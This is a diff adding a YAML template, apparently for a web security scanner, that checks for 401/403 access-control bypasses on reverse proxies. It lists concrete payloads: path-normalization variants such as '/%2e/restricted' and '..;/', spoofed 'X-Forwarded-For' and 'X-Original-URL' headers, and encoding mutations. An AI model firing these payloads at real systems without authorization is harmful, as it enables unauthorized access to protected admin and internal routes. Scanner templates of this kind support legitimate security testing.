@@ -1,0 +1,42 @@
+id: authbypass-403-bypass-headers
+vuln_class: auth-bypass
+title: 403/401 bypass via path normalization and override headers
+tech_signature:
+  surface:
+  - admin
+  - api
+  - internal
+  - restricted
+  backend:
+  - nginx
+  - apache
+  - envoy
+  - haproxy
+injection_points:
+- in: path-segment
+  field: /{restricted}
+- in: header
+  field: X-Original-URL|X-Rewrite-URL|X-Forwarded-For|X-Custom-IP-Authorization
+payloads:
+- /restricted/ -> /restricted/.
+- /restricted -> /%2e/restricted
+- /restricted -> /restricted/..;/
+- 'X-Forwarded-For: 127.0.0.1'
+- 'X-Original-URL: /restricted'
+mutations:
+- url-encode
+- double-encode
+oracle:
+  type: status-delta
+  signal: a route returning 401/403 returns 200 with its protected body after a normalization/header
+    variant
+  detect:
+    status_in:
+    - 200
+severity: high
+impact_class: true
+waf_bypass: true
+chaining: []
+sources:
+- corpus: generic-technique
+  ref: reverse-proxy access-control normalization
